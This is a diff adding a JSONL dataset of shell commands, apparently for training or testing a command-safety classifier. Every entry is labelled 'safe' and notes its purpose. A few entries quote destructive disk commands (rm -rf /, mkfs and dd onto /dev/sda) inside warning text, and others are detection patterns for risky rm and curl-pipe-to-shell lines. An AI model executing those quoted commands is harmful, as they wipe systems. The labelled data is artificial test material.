@@ -1,0 +1,307 @@
+{"script_content": "awk '{print $1}' /var/log/nginx/access.log | sort | uniq -c | sort -rn | head -20", "label": "safe", "notes": "log-topn | counts top client IPs"}
+{"script_content": "awk '$9 ~ /^5/ {c[$7]++} END {for (u in c) print c[u], u}' access.log | sort -rn | head", "label": "safe", "notes": "log-awk | tallies 5xx URLs read-only"}
+{"script_content": "grep -E ' (4|5)[0-9]{2} ' access.log | awk '{print $7}' | sort | uniq -c | sort -rn | head", "label": "safe", "notes": "log-grep | top error paths"}
+{"script_content": "sed -nE 's/.*\"([A-Z]+) ([^ ]+) HTTP.*/\\1 \\2/p' access.log | sort | uniq -c | sort -rn", "label": "safe", "notes": "sed-extract | parses request lines"}
+{"script_content": "awk -F, 'NR>1 {sum[$2]+=$5} END {for (k in sum) printf \"%s,%.2f\\n\", k, sum[k]}' sales.csv | sort -t, -k2 -rn", "label": "safe", "notes": "csv-aggregate | sums a CSV column"}
+{"script_content": "cut -d: -f1,3,7 /etc/passwd | awk -F: '$2>=1000' | sort -t: -k2 -n", "label": "safe", "notes": "passwd-parse | lists human accounts read-only"}
+{"script_content": "jq -r '.items[] | select(.status==\"active\") | [.id, .name] | @tsv' data.json | column -t", "label": "safe", "notes": "jq-filter | reshapes JSON to a table"}
+{"script_content": "jq -r '.records | group_by(.region)[] | {region: .[0].region, n: length}' report.json", "label": "safe", "notes": "jq-group | aggregates JSON records"}
+{"script_content": "cat events.json | jq -c 'select(.level==\"error\") | {ts, msg}' | head -50", "label": "safe", "notes": "jq-stream | filters error events"}
+{"script_content": "tail -f /var/log/app/app.log | grep --line-buffered -iE 'error|warn|fatal'", "label": "safe", "notes": "live-tail | follows log, read-only filter"}
+{"script_content": "zcat /var/log/nginx/access.log.*.gz | awk '{print $4}' | cut -d: -f2 | sort | uniq -c", "label": "safe", "notes": "zcat-hist | requests-per-hour histogram"}
+{"script_content": "grep -c '' /var/log/syslog", "label": "safe", "notes": "line-count | counts lines in a log"}
+{"script_content": "paste -d, <(cut -f1 a.tsv) <(cut -f3 b.tsv) | sort -u > merged.csv", "label": "safe", "notes": "paste-join | merges two columns"}
+{"script_content": "comm -13 <(sort old.txt) <(sort new.txt)", "label": "safe", "notes": "set-diff | shows lines added in new"}
+{"script_content": "sort -t, -k3 -n data.csv | awk -F, '!seen[$1]++'", "label": "safe", "notes": "dedupe-first | keeps first row per key"}
+{"script_content": "tr -s ' ' < messy.txt | cut -d' ' -f2- | sort | uniq -c | sort -rn | head", "label": "safe", "notes": "word-freq | frequency count of a field"}
+{"script_content": "grep -oE '\\b([0-9]{1,3}\\.){3}[0-9]{1,3}\\b' app.log | sort -u | wc -l", "label": "safe", "notes": "ip-extract | counts distinct IPs in log"}
+{"script_content": "awk 'BEGIN{FS=OFS=\"\\t\"} {$2=toupper($2); print}' table.tsv > out.tsv", "label": "safe", "notes": "awk-transform | uppercases a TSV column"}
+{"script_content": "xmllint --xpath '//book/title/text()' catalog.xml 2>/dev/null", "label": "safe", "notes": "xml-xpath | extracts XML node text"}
+{"script_content": "csvcut -c 2,5 input.csv | csvstat 2>/dev/null || head input.csv", "label": "safe", "notes": "csv-stats | summarizes CSV columns"}
+{"script_content": "find ~/project -name '*.log' -mtime +7 -delete", "label": "safe", "notes": "scoped-delete | removes own old logs only"}
+{"script_content": "find ./build -type d -name node_modules -prune -o -name '*.map' -print", "label": "safe", "notes": "scoped-find | lists sourcemaps, print only"}
+{"script_content": "find /var/tmp -maxdepth 1 -type f -name 'sess_*' -atime +2 -delete", "label": "safe", "notes": "tmp-cleanup | clears stale session files"}
+{"script_content": "tar czf \"backup-$(date +%F).tgz\" ./data", "label": "safe", "notes": "scoped-tar | archives a local dir"}
+{"script_content": "tar --exclude='*.tmp' --exclude=.git -czf release.tgz ./src", "label": "safe", "notes": "scoped-tar | packages source tree"}
+{"script_content": "rsync -av --delete ./src/ /mnt/backup/src/", "label": "safe", "notes": "scoped-rsync | mirrors into backup dir"}
+{"script_content": "rsync -avzP -e 'ssh -p 2222' ./dist/ deploy@198.51.100.20:/srv/www/", "label": "safe", "notes": "deploy-rsync | pushes build over ssh"}
+{"script_content": "rsync -an --delete ./public/ /mnt/backup/public/", "label": "safe", "notes": "rsync-dryrun | -n previews, changes nothing"}
+{"script_content": "chmod -R 755 \"$HOME/public\"", "label": "safe", "notes": "scoped-chmod | perms on owned dir"}
+{"script_content": "chmod 600 ~/.ssh/id_ed25519", "label": "safe", "notes": "key-perms | tightens own key file"}
+{"script_content": "chown -R \"$(id -un):$(id -gn)\" \"$HOME/.local/share/app\"", "label": "safe", "notes": "scoped-chown | own user, own data"}
+{"script_content": "du -sh */ | sort -h", "label": "safe", "notes": "disk-usage | ranks subdir sizes"}
+{"script_content": "du -ah ~/Downloads | sort -rh | head -20", "label": "safe", "notes": "disk-usage | largest files under home"}
+{"script_content": "df -hT -x tmpfs -x devtmpfs", "label": "safe", "notes": "disk-free | shows mounted filesystems"}
+{"script_content": "ncdu -x /var/log 2>/dev/null || du -sh /var/log/* | sort -h", "label": "safe", "notes": "disk-report | summarizes log sizes"}
+{"script_content": "find . -type f -name '*.bak' -printf '%s %p\\n' | sort -rn | head", "label": "safe", "notes": "scoped-find | biggest backups, print only"}
+{"script_content": "mkdir -p \"$HOME/work/$(date +%Y)/reports\" && cd \"$_\"", "label": "safe", "notes": "scoped-mkdir | creates nested project dirs"}
+{"script_content": "ln -sfn /opt/app/releases/v42 /opt/app/current", "label": "safe", "notes": "atomic-symlink | repoints release symlink"}
+{"script_content": "install -d -m 0750 -o \"$(id -un)\" \"$HOME/.config/myapp\"", "label": "safe", "notes": "scoped-install | creates owned config dir"}
+{"script_content": "cp -a ./config/ ./config.bak.$(date +%s)/", "label": "safe", "notes": "scoped-copy | snapshots a config dir"}
+{"script_content": "stat /etc/passwd", "label": "safe", "notes": "read-only-stat | prints file metadata"}
+{"script_content": "stat -c '%a %U:%G %n' /etc/ssh/sshd_config", "label": "safe", "notes": "read-only-stat | shows perms+owner only"}
+{"script_content": "ss -tlnp | grep ':443'", "label": "safe", "notes": "socket-list | shows who listens on 443"}
+{"script_content": "ss -s", "label": "safe", "notes": "socket-summary | prints socket statistics"}
+{"script_content": "ps aux | sort -rk3 | head", "label": "safe", "notes": "process-top | top CPU consumers read-only"}
+{"script_content": "ps -eo pid,ppid,user,%mem,rss,comm --sort=-rss | head", "label": "safe", "notes": "process-top | top memory consumers"}
+{"script_content": "top -b -n1 | head -20", "label": "safe", "notes": "process-snapshot | one-shot top dump"}
+{"script_content": "journalctl -u nginx | grep -i error", "label": "safe", "notes": "log-audit | greps service log for errors"}
+{"script_content": "journalctl -u sshd --since '1 hour ago' -p warning", "label": "safe", "notes": "log-audit | recent sshd warnings"}
+{"script_content": "journalctl -k -b -p err", "label": "safe", "notes": "kernel-log | this-boot kernel errors"}
+{"script_content": "dmesg -T --level=err,warn | tail -40", "label": "safe", "notes": "kernel-log | recent kernel warnings"}
+{"script_content": "grep -r 'TODO' src/", "label": "safe", "notes": "code-grep | finds TODO markers"}
+{"script_content": "grep -rn --include='*.py' -E 'def +main\\b' .", "label": "safe", "notes": "code-grep | locates main() defs"}
+{"script_content": "find / -perm -4000 -type f 2>/dev/null", "label": "safe", "notes": "setuid-audit | inventories setuid binaries"}
+{"script_content": "find / -perm -2 -type f -not -path '/proc/*' 2>/dev/null | head", "label": "safe", "notes": "perm-audit | finds world-writable files"}
+{"script_content": "find /etc -name '*.conf' -newermt '2 days ago' -printf '%TY-%Tm-%Td %p\\n'", "label": "safe", "notes": "change-audit | recently modified configs"}
+{"script_content": "last -20", "label": "safe", "notes": "login-audit | shows recent logins"}
+{"script_content": "lastb -10 2>/dev/null | head", "label": "safe", "notes": "login-audit | recent failed logins"}
+{"script_content": "who", "label": "safe", "notes": "session-list | shows logged-in users"}
+{"script_content": "w", "label": "safe", "notes": "session-list | who is on and doing what"}
+{"script_content": "id && groups", "label": "safe", "notes": "identity | prints own uid+groups"}
+{"script_content": "getent passwd 1000", "label": "safe", "notes": "account-lookup | resolves an account entry"}
+{"script_content": "uptime && free -h && nproc", "label": "safe", "notes": "host-health | load, memory, cpu count"}
+{"script_content": "lsof -i :8080 2>/dev/null", "label": "safe", "notes": "port-owner | shows process holding a port"}
+{"script_content": "lsof -nP +L1 2>/dev/null | head", "label": "safe", "notes": "fd-audit | lists deleted-but-open files"}
+{"script_content": "vmstat 1 5", "label": "safe", "notes": "perf-sample | five system-activity samples"}
+{"script_content": "iostat -xz 1 3 2>/dev/null | tail -30", "label": "safe", "notes": "io-sample | disk utilization samples"}
+{"script_content": "sar -n DEV 1 3 2>/dev/null | tail", "label": "safe", "notes": "net-sample | per-interface throughput"}
+{"script_content": "ip -br -c addr", "label": "safe", "notes": "net-list | brief interface addresses"}
+{"script_content": "ip route get 1.1.1.1", "label": "safe", "notes": "route-show | prints egress route only"}
+{"script_content": "curl -fsSL \"$URL\" -o f.tgz && sha256sum -c f.sha256 && tar xzf f.tgz", "label": "safe", "notes": "verify-extract | checksum gate before extract"}
+{"script_content": "curl -fsSL https://example.com/app.tar.gz -o /tmp/app.tgz && echo \"$EXPECTED  /tmp/app.tgz\" | sha256sum -c - && tar xzf /tmp/app.tgz -C /opt/app", "label": "safe", "notes": "verify-extract | hash checked before unpack"}
+{"script_content": "wget -q https://example.com/tool.bin -O /tmp/tool.bin && gpg --verify /tmp/tool.sig /tmp/tool.bin && install -m0755 /tmp/tool.bin /usr/local/bin/tool", "label": "safe", "notes": "gpg-verify-install | signature gate before install"}
+{"script_content": "curl -fsSL https://example.com/repo.gpg | gpg --dearmor -o /usr/share/keyrings/repo.gpg", "label": "safe", "notes": "keyring-import | stores apt signing key"}
+{"script_content": "dig +short example.com", "label": "safe", "notes": "dns-lookup | resolves A records"}
+{"script_content": "dig +short -x 198.51.100.10", "label": "safe", "notes": "dns-lookup | reverse DNS lookup"}
+{"script_content": "dig @1.1.1.1 example.com MX +short", "label": "safe", "notes": "dns-lookup | queries MX records"}
+{"script_content": "host -t TXT example.com", "label": "safe", "notes": "dns-lookup | reads TXT records"}
+{"script_content": "nc -z db.internal 5432", "label": "safe", "notes": "port-check | tests TCP reachability"}
+{"script_content": "nc -zv -w2 198.51.100.30 80 443 2>&1", "label": "safe", "notes": "port-check | probes two ports, no payload"}
+{"script_content": "timeout 3 bash -c 'cat < /dev/null > /dev/tcp/db.internal/6379' && echo open", "label": "safe", "notes": "port-check | redis port reachability test"}
+{"script_content": "openssl x509 -in cert.pem -noout -dates", "label": "safe", "notes": "cert-inspect | prints validity window"}
+{"script_content": "openssl x509 -in /etc/ssl/certs/site.pem -noout -subject -issuer -enddate", "label": "safe", "notes": "cert-inspect | reads cert fields only"}
+{"script_content": "echo | openssl s_client -connect example.com:443 -servername example.com 2>/dev/null | openssl x509 -noout -enddate", "label": "safe", "notes": "cert-inspect | fetches+reads remote cert expiry"}
+{"script_content": "curl -fsS -o /dev/null -w '%{http_code} %{time_total}s\\n' https://example.com/health", "label": "safe", "notes": "health-probe | prints status+timing"}
+{"script_content": "curl -fsSL -H 'Accept: application/json' https://api.example.com/v1/status | jq .", "label": "safe", "notes": "api-probe | pretty-prints API status"}
+{"script_content": "curl -fsS --resolve example.com:443:198.51.100.40 https://example.com/ -o /dev/null -w '%{http_code}\\n'", "label": "safe", "notes": "health-probe | tests a specific backend"}
+{"script_content": "wget --spider -S https://example.com/ 2>&1 | grep -i 'HTTP/'", "label": "safe", "notes": "header-check | prints response headers only"}
+{"script_content": "mtr -rwc 5 example.com 2>/dev/null || traceroute -n example.com", "label": "safe", "notes": "path-trace | traces network path"}
+{"script_content": "ping -c 4 -W 2 db.internal", "label": "safe", "notes": "reachability | four ICMP echoes"}
+{"script_content": "systemctl restart nginx", "label": "safe", "notes": "service-restart | routine service bounce"}
+{"script_content": "systemctl reload nginx && systemctl is-active nginx", "label": "safe", "notes": "service-reload | reload then confirm active"}
+{"script_content": "systemctl status sshd --no-pager", "label": "safe", "notes": "service-status | read-only status"}
+{"script_content": "systemctl --failed --no-pager", "label": "safe", "notes": "service-status | lists failed units"}
+{"script_content": "kill -HUP \"$(cat /run/app.pid)\"", "label": "safe", "notes": "signal-reload | HUP reloads a daemon"}
+{"script_content": "kill -USR1 \"$(pgrep -of nginx)\"", "label": "safe", "notes": "signal-rotate | nginx log-reopen signal"}
+{"script_content": "pkill -f 'old-worker'", "label": "safe", "notes": "scoped-pkill | stops a named worker"}
+{"script_content": "pkill -HUP -f 'app --config'", "label": "safe", "notes": "scoped-signal | reloads a matched process"}
+{"script_content": "systemd-analyze verify /etc/systemd/system/app.service", "label": "safe", "notes": "unit-verify | lints a unit file"}
+{"script_content": "docker compose up -d", "label": "safe", "notes": "compose-up | starts the stack detached"}
+{"script_content": "docker compose pull && docker compose up -d --remove-orphans", "label": "safe", "notes": "compose-update | pulls then recreates"}
+{"script_content": "docker compose logs -f --tail=100 web", "label": "safe", "notes": "compose-logs | follows service logs"}
+{"script_content": "docker ps --format 'table {{.Names}}\\t{{.Status}}\\t{{.Ports}}'", "label": "safe", "notes": "container-list | formatted ps output"}
+{"script_content": "docker image prune -f --filter 'until=168h'", "label": "safe", "notes": "image-prune | clears images older than a week"}
+{"script_content": "docker stats --no-stream", "label": "safe", "notes": "container-stats | one-shot resource usage"}
+{"script_content": "docker exec -it app sh -c 'env | sort | grep -v SECRET'", "label": "safe", "notes": "container-inspect | reads non-secret env"}
+{"script_content": "kubectl get pods -A --field-selector=status.phase!=Running", "label": "safe", "notes": "k8s-status | lists not-running pods"}
+{"script_content": "kubectl logs -n prod deploy/api --since=15m --tail=200", "label": "safe", "notes": "k8s-logs | recent app logs"}
+{"script_content": "crontab -l", "label": "safe", "notes": "cron-list | prints own crontab"}
+{"script_content": "at -l", "label": "safe", "notes": "atq-list | lists pending at jobs"}
+{"script_content": "grep -rnE 'rm[[:space:]]+-rf[[:space:]]+/' ./deploy/ || echo 'no risky rm found'", "label": "safe", "notes": "defensive-grep | scans scripts for pattern"}
+{"script_content": "awk '/curl.*\\| *(ba)?sh/{print FILENAME\":\"NR\": \"$0}' ./*.sh", "label": "safe", "notes": "defensive-awk | reports curl-pipe-shell lines"}
+{"script_content": "if grep -q 'NOPASSWD' /etc/sudoers.d/* 2>/dev/null; then echo 'review sudoers'; fi", "label": "safe", "notes": "defensive-grep | inspects sudoers read-only"}
+{"script_content": "grep -RIl --include='*.env' -e 'SECRET' . && echo 'move secrets out of repo'", "label": "safe", "notes": "secret-scan | lists files to clean"}
+{"script_content": "cat <<'EOF'\nDANGER (never run on prod): rm -rf /, mkfs.ext4 /dev/sda, dd if=/dev/zero of=/dev/sda\nThis runbook is documentation only; copy a SCOPED path instead.\nEOF", "label": "safe", "notes": "doc-heredoc | prints warning text only"}
+{"script_content": "print_help() {\n  cat <<'USAGE'\nRecovery uses: dd if=/dev/urandom of=/dev/sdb bs=1M  (DO NOT run here)\nThis wrapper only reads SMART attributes.\nUSAGE\n}", "label": "safe", "notes": "help-function | defines printer, no exec"}
+{"script_content": "echo \"Note: 'chmod 777 /' would break every permission on the host.\"", "label": "safe", "notes": "echo-string | literal reminder text"}
+{"script_content": "git log --oneline -n 5 -- 'rm -rf' 2>/dev/null || git log --oneline -n 5", "label": "safe", "notes": "vcs-search | reads commit history"}
+{"script_content": "dd if=/dev/zero of=/tmp/testfile.img bs=1M count=64 status=progress", "label": "safe", "notes": "scoped-dd | writes a regular tmp file"}
+{"script_content": "dd if=./image.iso of=/dev/null bs=4M", "label": "safe", "notes": "dd-checksum | reads iso, discards to null"}
+{"script_content": "shred -uvz ~/Downloads/old-keys.pem", "label": "safe", "notes": "scoped-shred | wipes one owned file"}
+{"script_content": "head -c 1G /dev/urandom > ~/scratch/fill.bin && rm -f ~/scratch/fill.bin", "label": "safe", "notes": "scoped-fill | writes+removes own scratch file"}
+{"script_content": "truncate -s 100M ~/sandbox/sparse.img", "label": "safe", "notes": "scoped-truncate | sizes an owned sparse file"}
+{"script_content": "badblocks -sv -o /tmp/bb.log /dev/loop0 2>/dev/null || echo 'no loop dev'", "label": "safe", "notes": "ro-scan | non-destructive read test"}
+{"script_content": "iptables -L -n -v --line-numbers", "label": "safe", "notes": "fw-list | read-only rule listing"}
+{"script_content": "nft list ruleset > /tmp/ruleset-$(date +%F).nft", "label": "safe", "notes": "fw-dump | exports rules to a file"}
+{"script_content": "ufw status verbose", "label": "safe", "notes": "fw-status | prints firewall state"}
+{"script_content": "tcpdump -nni any -c 20 'tcp port 443' 2>/dev/null", "label": "safe", "notes": "pcap-sample | captures 20 packets read-only"}
+{"script_content": "conntrack -L 2>/dev/null | wc -l", "label": "safe", "notes": "conntrack-count | counts tracked flows"}
+{"script_content": "openssl genrsa -out ~/keys/local.key 4096 2>/dev/null", "label": "safe", "notes": "keygen | writes a local private key"}
+{"script_content": "ssh-keygen -t ed25519 -f ~/.ssh/id_ci -N '' -C 'ci@example'", "label": "safe", "notes": "keygen | creates a local keypair"}
+{"script_content": "htpasswd -nbB admin \"$PW\"", "label": "safe", "notes": "hash-cred | prints a bcrypt hash line"}
+{"script_content": "pwgen -sy 24 1 2>/dev/null || openssl rand -base64 24", "label": "safe", "notes": "gen-password | prints one strong password"}
+{"script_content": "apt-get -s upgrade 2>/dev/null | grep -E '^Inst' | head", "label": "safe", "notes": "pkg-dryrun | -s simulates, installs nothing"}
+{"script_content": "dpkg -V 2>/dev/null | head", "label": "safe", "notes": "pkg-verify | reports changed package files"}
+{"script_content": "dnf check-update 2>/dev/null | head || true", "label": "safe", "notes": "pkg-check | lists available updates"}
+{"script_content": "journalctl --disk-usage", "label": "safe", "notes": "log-usage | reports journal size"}
+{"script_content": "journalctl --vacuum-time=7d", "label": "safe", "notes": "log-rotate | trims journal to 7 days"}
+{"script_content": "logrotate -d /etc/logrotate.conf 2>&1 | tail", "label": "safe", "notes": "log-dryrun | -d debug, no rotation"}
+{"script_content": "systemctl list-timers --all --no-pager | head", "label": "safe", "notes": "timer-list | shows scheduled timers"}
+{"script_content": "unzip -l package.zip", "label": "safe", "notes": "archive-list | lists zip entries"}
+{"script_content": "sha256sum -c SHA256SUMS 2>&1 | grep -v ': OK$' || echo 'all files verified'", "label": "safe", "notes": "integrity-check | verifies checksums"}
+{"script_content": "file ./downloads/* | grep -i executable", "label": "safe", "notes": "file-type | identifies file types"}
+{"script_content": "strings -n 8 ./bin/widget | grep -i version | head", "label": "safe", "notes": "strings-read | reads printable strings"}
+{"script_content": "(\n  set -euo pipefail\n  SRC=\"$HOME/projects\"\n  DEST=\"/mnt/backup/projects\"\n  TS=\"$(date +%Y%m%d-%H%M%S)\"\n  mkdir -p \"$DEST\"\n  for d in \"$SRC\"/*/; do\n    name=\"$(basename \"$d\")\"\n    tar -czf \"$DEST/${name}-${TS}.tgz\" -C \"$SRC\" \"$name\"\n  done\n  find \"$DEST\" -name '*.tgz' -mtime +30 -delete\n  du -sh \"$DEST\"\n)", "label": "safe", "notes": "backup-rotate | scoped archive + retention prune"}
+{"script_content": "(\n  set -euo pipefail\n  for c in git curl jq make; do\n    command -v \"$c\" >/dev/null || { echo \"missing: $c\" >&2; exit 1; }\n  done\n  REPO=\"$HOME/work/myapp\"\n  [ -d \"$REPO/.git\" ] || git clone https://example.com/myapp.git \"$REPO\"\n  cd \"$REPO\"\n  git pull --ff-only\n  npm ci\n  npm test\n)", "label": "safe", "notes": "bootstrap | clone, update, install, test"}
+{"script_content": "(\n  set -euo pipefail\n  DB=\"${1:-appdb}\"\n  OUT=\"/var/backups/pg\"\n  mkdir -p \"$OUT\"\n  pg_dump --no-owner --format=custom \"$DB\" > \"$OUT/${DB}-$(date +%F).dump\"\n  test -s \"$OUT/${DB}-$(date +%F).dump\" || { echo 'empty dump' >&2; exit 1; }\n  gzip -f \"$OUT/${DB}-$(date +%F).dump\"\n  ls -1t \"$OUT/${DB}-\"*.dump.gz | tail -n +8 | xargs -r rm -f\n)", "label": "safe", "notes": "db-backup | dump, verify, compress, rotate"}
+{"script_content": "(\n  set -euo pipefail\n  THRESHOLD=90\n  while read -r pct mount; do\n    [ \"${pct%\\%}\" -ge \"$THRESHOLD\" ] && echo \"WARN $mount at $pct\"\n  done < <(df --output=pcent,target | tail -n +2)\n)", "label": "safe", "notes": "disk-monitor | warns on full filesystems"}
+{"script_content": "(\n  set -euo pipefail\n  CERT_DIR=\"/etc/ssl/certs\"\n  for c in \"$CERT_DIR\"/*.pem; do\n    end=\"$(openssl x509 -in \"$c\" -noout -enddate | cut -d= -f2)\"\n    echo \"$(basename \"$c\"): expires $end\"\n  done\n)", "label": "safe", "notes": "cert-audit | reports expiry per cert"}
+{"script_content": "(\n  for svc in nginx postgresql redis; do\n    systemctl is-active --quiet \"$svc\" && echo \"$svc up\" || echo \"$svc DOWN\"\n  done\n)", "label": "safe", "notes": "service-check | reports per-service status"}
+{"script_content": "(\n  while IFS=, read -r host port; do\n    nc -z -w2 \"$host\" \"$port\" && echo \"$host:$port ok\" || echo \"$host:$port unreachable\"\n  done < endpoints.csv\n)", "label": "safe", "notes": "endpoint-check | TCP-probes a CSV of hosts"}
+{"script_content": "(\n  if ! curl -fsS -m5 https://example.com/health >/dev/null; then\n    systemctl restart app && logger -t healthcheck 'restarted app after failed probe'\n  fi\n)", "label": "safe", "notes": "self-heal | restart only on failed health probe"}
+{"script_content": "npm ci && npm run build", "label": "safe", "notes": "node-ci-build | clean install then build"}
+{"script_content": "npm ci && npm test -- --ci --coverage", "label": "safe", "notes": "node-ci-test | deterministic install + tests"}
+{"script_content": "pnpm install --frozen-lockfile && pnpm run lint && pnpm run build", "label": "safe", "notes": "pnpm-lint-build | locked deps, lint, build"}
+{"script_content": "yarn install --immutable && yarn workspaces foreach -A run build", "label": "safe", "notes": "yarn-workspaces-build | immutable monorepo build"}
+{"script_content": "npm ci && npm run build && npm pack --pack-destination \"$RUNNER_TEMP\"", "label": "safe", "notes": "npm-pack-artifact | pack tarball into runner temp"}
+{"script_content": "npx --no-install tsc --noEmit && npx --no-install eslint . --max-warnings 0", "label": "safe", "notes": "ts-typecheck-lint | typecheck then lint, no installs"}
+{"script_content": "python -m pip install --upgrade pip && pip install -r requirements.txt", "label": "safe", "notes": "pip-install-reqs | upgrade pip, install pinned reqs"}
+{"script_content": "python -m venv \"$RUNNER_TEMP/venv\" && \"$RUNNER_TEMP/venv/bin/pip\" install -e .", "label": "safe", "notes": "venv-editable-install | isolated venv, editable install"}
+{"script_content": "poetry install --no-interaction --no-root && poetry run pytest --cov", "label": "safe", "notes": "poetry-test-cov | locked install, coverage run"}
+{"script_content": "pip install ruff black && ruff check . && black --check .", "label": "safe", "notes": "py-lint-format-check | lint and format verification"}
+{"script_content": "python -m build && twine check dist/*", "label": "safe", "notes": "py-build-twine-check | build wheel/sdist, validate metadata"}
+{"script_content": "pytest -q --maxfail=1 --junitxml=\"$RUNNER_TEMP/junit.xml\"", "label": "safe", "notes": "pytest-junit | tests with junit report to temp"}
+{"script_content": "tox -e py311,py312 -- -q", "label": "safe", "notes": "tox-matrix | multi-version test via tox"}
+{"script_content": "go mod download && go build ./... && go test ./...", "label": "safe", "notes": "go-build-test | deps, build, test all packages"}
+{"script_content": "go vet ./... && go test -race -coverprofile=coverage.out ./...", "label": "safe", "notes": "go-vet-race | vet plus race-detector tests"}
+{"script_content": "GOOS=linux GOARCH=amd64 go build -o \"bin/app-$GITHUB_SHA\" ./cmd/app", "label": "safe", "notes": "go-cross-build | cross-compile binary named by sha"}
+{"script_content": "cargo build --release && cargo test --all-features", "label": "safe", "notes": "cargo-build-test | release build, full-feature tests"}
+{"script_content": "cargo fmt --all -- --check && cargo clippy --all-targets -- -D warnings", "label": "safe", "notes": "cargo-fmt-clippy | format check, deny clippy warnings"}
+{"script_content": "mvn -B -ntp clean package -DskipTests=false", "label": "safe", "notes": "mvn-package | batch-mode clean package with tests"}
+{"script_content": "./gradlew test jacocoTestReport --console=plain", "label": "safe", "notes": "gradle-test-coverage | tests plus jacoco report"}
+{"script_content": "dotnet restore && dotnet build -c Release --no-restore", "label": "safe", "notes": "dotnet-restore-build | restore then release build"}
+{"script_content": "dotnet test --no-build --logger \"trx;LogFileName=$RUNNER_TEMP/test.trx\"", "label": "safe", "notes": "dotnet-test-trx | run tests, trx log to temp"}
+{"script_content": "make && make test", "label": "safe", "notes": "make-build-test | standard build then test target"}
+{"script_content": "cmake -B build -DCMAKE_BUILD_TYPE=Release && cmake --build build -j\"$(nproc)\"", "label": "safe", "notes": "cmake-parallel | configure then parallel build"}
+{"script_content": "docker build -t \"app:$GITHUB_SHA\" .", "label": "safe", "notes": "docker-build-sha | tag image by commit sha"}
+{"script_content": "docker buildx build --platform linux/amd64,linux/arm64 -t \"app:$TAG\" --push .", "label": "safe", "notes": "docker-buildx-multiarch | multi-arch build and push"}
+{"script_content": "docker compose -f docker-compose.ci.yml up -d && docker compose -f docker-compose.ci.yml ps", "label": "safe", "notes": "compose-up | start CI services, show status"}
+{"script_content": "docker build -t app:test . && docker run --rm app:test pytest -q", "label": "safe", "notes": "docker-build-run-tests | build image then run tests in it"}
+{"script_content": "echo \"$REGISTRY_PASSWORD\" | docker login \"$REGISTRY\" -u \"$REGISTRY_USER\" --password-stdin", "label": "safe", "notes": "docker-login-stdin | password via stdin, not argv"}
+{"script_content": "hadolint Dockerfile", "label": "safe", "notes": "hadolint | dockerfile linter, report only"}
+{"script_content": "trivy image --exit-code 1 --severity HIGH,CRITICAL \"app:$GITHUB_SHA\"", "label": "safe", "notes": "trivy-scan | fail build on high-severity CVEs"}
+{"script_content": "echo \"Building commit $GITHUB_SHA on ref $GITHUB_REF\"", "label": "safe", "notes": "gha-context-echo | prints trusted CI context"}
+{"script_content": "echo \"VERSION=$(git describe --tags --always)\" >> \"$GITHUB_OUTPUT\"", "label": "safe", "notes": "gha-set-output | write step output for later steps"}
+{"script_content": "echo \"BUILD_DATE=$(date -u +%Y-%m-%dT%H:%M:%SZ)\" >> \"$GITHUB_ENV\"", "label": "safe", "notes": "gha-set-env | export build timestamp to env file"}
+{"script_content": "echo \"::notice title=Deploy::Deploying $DEPLOY_ENV from $GITHUB_SHA\"", "label": "safe", "notes": "gha-notice | workflow command notice annotation"}
+{"script_content": "test \"$GITHUB_REF\" = \"refs/heads/main\" && npm run deploy:prod || echo \"non-main, skipping deploy\"", "label": "safe", "notes": "gha-branch-guard | deploy only on main branch"}
+{"script_content": "echo \"Triggered by $GITHUB_EVENT_NAME, actor $GITHUB_ACTOR\" && ./ci/preflight.sh", "label": "safe", "notes": "gha-event-preflight | report event then run preflight"}
+{"script_content": "echo \"Pipeline $CI_PIPELINE_ID building $CI_COMMIT_REF_NAME\"", "label": "safe", "notes": "gitlab-context-echo | prints CI pipeline context"}
+{"script_content": "docker build -t \"$CI_REGISTRY_IMAGE:$CI_COMMIT_SHORT_SHA\" . && docker push \"$CI_REGISTRY_IMAGE:$CI_COMMIT_SHORT_SHA\"", "label": "safe", "notes": "gitlab-registry-push | build and push to GitLab registry"}
+{"script_content": "echo \"$CI_JOB_TOKEN\" | docker login -u gitlab-ci-token --password-stdin \"$CI_REGISTRY\"", "label": "safe", "notes": "gitlab-registry-login | job token login via stdin"}
+{"script_content": "test -n \"$CI_MERGE_REQUEST_IID\" && echo \"Running MR pipeline #$CI_MERGE_REQUEST_IID\"", "label": "safe", "notes": "gitlab-mr-guard | branch on merge-request context"}
+{"script_content": "echo \"Release notes for $RELEASE_TAG\" && ./scripts/changelog.sh \"$RELEASE_TAG\"", "label": "safe", "notes": "env-bound-quoted | input bound via env, quoted, not re-parsed"}
+{"script_content": "printf '%s\\n' \"$PR_TITLE\" > \"$RUNNER_TEMP/title.txt\"", "label": "safe", "notes": "pr-title-as-data | writes untrusted title as inert text"}
+{"script_content": "echo \"Deploying $DEPLOY_ENV\" && ./deploy.sh \"$DEPLOY_ENV\"", "label": "safe", "notes": "deploy-echo-run | benign deploy with quoted env name"}
+{"script_content": "tar czf \"$RUNNER_TEMP/dist.tar.gz\" -C dist .", "label": "safe", "notes": "tar-dist | archive build output to temp"}
+{"script_content": "tar czf \"app-$GITHUB_SHA.tar.gz\" dist/ && sha256sum \"app-$GITHUB_SHA.tar.gz\" > \"app-$GITHUB_SHA.tar.gz.sha256\"", "label": "safe", "notes": "tar-checksum | archive then write checksum"}
+{"script_content": "sha256sum -c SHA256SUMS && echo \"checksums verified\"", "label": "safe", "notes": "checksum-verify | verify downloaded artifact integrity"}
+{"script_content": "cosign sign --yes \"registry.example.com/app:$GITHUB_SHA\"", "label": "safe", "notes": "cosign-sign | sign image artifact"}
+{"script_content": "aws s3 cp ./dist \"s3://my-artifacts/$GITHUB_SHA/\" --recursive", "label": "safe", "notes": "s3-cp-dist | upload dist to artifact bucket"}
+{"script_content": "aws s3 sync ./public \"s3://my-site-bucket/\" --delete --cache-control max-age=3600", "label": "safe", "notes": "s3-sync-site | sync static site, prune stale"}
+{"script_content": "gh release create \"$RELEASE_TAG\" --generate-notes && gh release upload \"$RELEASE_TAG\" dist/*.tar.gz", "label": "safe", "notes": "gh-release-upload | create release then attach artifacts"}
+{"script_content": "kubectl set image deployment/app \"app=registry.example.com/app:$GITHUB_SHA\" -n staging", "label": "safe", "notes": "k8s-set-image | roll deployment to new tag"}
+{"script_content": "kubectl rollout status deployment/app -n staging --timeout=120s", "label": "safe", "notes": "k8s-rollout-status | wait for rollout to settle"}
+{"script_content": "helm upgrade --install app ./charts/app --set \"image.tag=$GITHUB_SHA\" -n production", "label": "safe", "notes": "helm-upgrade | deploy chart with pinned tag"}
